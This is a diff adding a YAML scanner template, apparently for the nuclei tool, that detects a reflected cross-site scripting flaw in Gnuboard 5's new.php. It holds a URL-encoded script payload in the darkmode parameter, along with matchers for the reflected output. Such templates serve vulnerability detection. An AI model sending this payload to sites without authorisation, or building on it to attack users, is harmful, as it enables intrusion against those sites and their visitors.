@@ -1,0 +1,37 @@
+id: gnuboard5-xss
+name: Gnuboard 5 - Cross-Site Scripting
+author: arafatansari
+severity: medium
+description: Gnuboard 5 contains a cross-site scripting vulnerability via the clean_xss_tags() function called in new.php.
+tags:
+- xss
+- gnuboard
+- gnuboard5
+- huntr
+- vuln
+- nuclei
+references:
+- https://huntr.dev/bounties/ad2a9b32-fe6c-43e9-9b05-2c77c58dde6a/
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /bbs/new.php?darkmode=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - header\"><script>alert(document.domain)</script>.css?
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
